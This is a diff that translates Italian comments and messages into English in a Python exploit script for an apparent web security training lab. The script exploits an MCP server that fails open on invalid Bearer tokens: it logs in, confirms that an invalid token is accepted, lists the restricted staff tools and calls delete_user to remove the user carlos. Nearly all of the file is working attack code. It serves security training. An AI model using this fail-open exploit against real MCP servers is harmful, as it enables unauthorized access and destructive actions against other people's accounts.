@@ -1,12 +1,11 @@
-#!/usr/bin/env python3
 """
-LAB 4 — MCP server authentication fails open
+LAB — MCP server authentication fails open
 
-Obiettivo: eliminare l'utente carlos sfruttando la gestione fail-open dei token non riconosciuti.
+Goal: delete the user carlos by exploiting fail-open handling of unrecognized tokens.
 
-Vulnerabilità: quando il server riceve un Bearer token non valido,
-invece di rifiutare la richiesta ricade su un'identità staff di default,
-esponendo i tool riservati (list_users, delete_user).
+Vulnerability: when the server receives an invalid Bearer token, instead of
+rejecting the request it falls back to a default staff identity, exposing
+restricted tools (list_users, delete_user).
 """
 
 import argparse
@@ -22,7 +21,7 @@ MCP_HEADERS = {
 
 
 def mcp(session, base, body, auth=None):
-    """Invia una richiesta JSON-RPC all'endpoint /mcp con eventuale Bearer token."""
+    """Send a JSON-RPC request to the /mcp endpoint with an optional Bearer token."""
     headers = dict(MCP_HEADERS)
     if auth is not None:
         headers["Authorization"] = "Bearer " + auth
@@ -30,15 +29,15 @@ def mcp(session, base, body, auth=None):
     return resp, parse_mcp(resp)
 
 def read_api_key(session, base):
-    """Estrae la API key dalla pagina /my-account dell'utente autenticato."""
+    """Extract the API key from the authenticated user's /my-account page."""
     acct = session.get(base + "/my-account").text
     m = re.search(r"API Key is:\s*([A-Za-z0-9]{20,})", acct)
     if not m:
-        raise RuntimeError("API key non trovata su /my-account (login fallito?)")
+        raise RuntimeError("API key not found on /my-account (login failed?)")
     return m.group(1)
 
 def find_tool(tools, keywords, required_params=None):
-    """Seleziona il tool più adatto da tools/list per keyword e parametri richiesti."""
+    """Select the best matching tool from tools/list by keywords and required parameters."""
     keywords = [k.lower() for k in keywords]
     required_params = required_params or []
     candidates = []
@@ -57,13 +56,13 @@ def find_tool(tools, keywords, required_params=None):
             candidates.append((score, t["name"]))
     if not candidates:
         raise RuntimeError(
-            f"Nessun tool trovato per keyword={keywords} required_params={required_params}"
+            f"No tool found for keywords={keywords} required_params={required_params}"
         )
     candidates.sort(key=lambda c: c[0], reverse=True)
     best_score = candidates[0][0]
     best = sorted(name for score, name in candidates if score == best_score)
     if len(best) > 1:
-        print(f"    [!] Più candidati ({best}), selezionato '{best[0]}'")
+        print(f"    [!] Multiple candidates ({best}), selected '{best[0]}'")
     return best[0]
 
 
@@ -72,37 +71,37 @@ INVALID_TOKEN = "invalidtoken123"
 
 def main():
     ap = argparse.ArgumentParser(description="Exploit Lab 4 - auth fails open")
-    ap.add_argument("url", help="URL base del lab")
-    ap.add_argument("--user", default="wiener", help="username web (default: wiener)")
-    ap.add_argument("--password", default="peter", help="password web (default: peter)")
+    ap.add_argument("url", help="Lab base URL")
+    ap.add_argument("--user", default="wiener", help="web username (default: wiener)")
+    ap.add_argument("--password", default="peter", help="web password (default: peter)")
     args = ap.parse_args()
     base = args.url.rstrip("/")
 
     s = requests.Session()
 
-    # Passo 1: autenticazione web e recupero della API key di riferimento.
+    # Step 1: web authentication and retrieval of the reference API key.
     web_login(s, base, args.user, args.password)
     valid_key = read_api_key(s, base)
-    print(f"[*] Utente '{args.user}', API key valida: {valid_key}")
+    print(f"[*] User '{args.user}', valid API key: {valid_key}")
 
-    # Passo 2: verifica del comportamento fail-open confrontando tre stati di auth.
+    # Step 2: verify fail-open behavior by comparing three auth states.
     r_none, _ = mcp(s, base, rpc_initialize(), auth=None)
     r_valid, _ = mcp(s, base, rpc_initialize(), auth=valid_key)
     r_inval, _ = mcp(s, base, rpc_initialize(), auth=INVALID_TOKEN)
-    print("[*] Test Bearer token su initialize:")
-    print(f"    nessun token   -> HTTP {r_none.status_code}")
-    print(f"    token valido   -> HTTP {r_valid.status_code}")
-    print(f"    token invalido -> HTTP {r_inval.status_code}")
+    print("[*] Bearer token test on initialize:")
+    print(f"    no token      -> HTTP {r_none.status_code}")
+    print(f"    valid token   -> HTTP {r_valid.status_code}")
+    print(f"    invalid token -> HTTP {r_inval.status_code}")
 
     if r_inval.status_code != 200:
-        print("[!] Token invalido rifiutato: fail-open non confermato.")
+        print("[!] Invalid token rejected: fail-open not confirmed.")
         return
 
-    # Passo 3: enumerazione dei tool esposti con il token non valido.
+    # Step 3: enumerate tools exposed with the invalid token.
     _, tools_resp = mcp(s, base, rpc_tools_list(), auth=INVALID_TOKEN)
     tools = tools_resp.get("result", {}).get("tools", [])
     names = [t["name"] for t in tools]
-    print(f"[+] Fail-open confermato, tool visibili: {names}")
+    print(f"[+] Fail-open confirmed, visible tools: {names}")
 
     list_tool = None
     try:
@@ -112,9 +111,9 @@ def main():
     delete_tool = find_tool(
         tools, ["delete", "remove", "user"], required_params=["username"]
     )
-    print(f"    tool staff individuati: list='{list_tool}', delete='{delete_tool}'")
+    print(f"    staff tools found: list='{list_tool}', delete='{delete_tool}'")
 
-    # Passo 4: rimozione dell'utente target tramite il tool riservato.
+    # Step 4: delete the target user via the restricted tool.
     _, res = mcp(
         s,
         base,
@@ -125,9 +124,9 @@ def main():
 
     status = lab_status(s, base)
     if status == "solved":
-        print("[+] carlos eliminato -> LAB 4 RISOLTO")
+        print("[+] carlos deleted -> LAB 4 SOLVED")
     else:
-        print(f"[!] Stato lab: {status}")
+        print(f"[!] Lab status: {status}")
 
 
 if __name__ == "__main__":
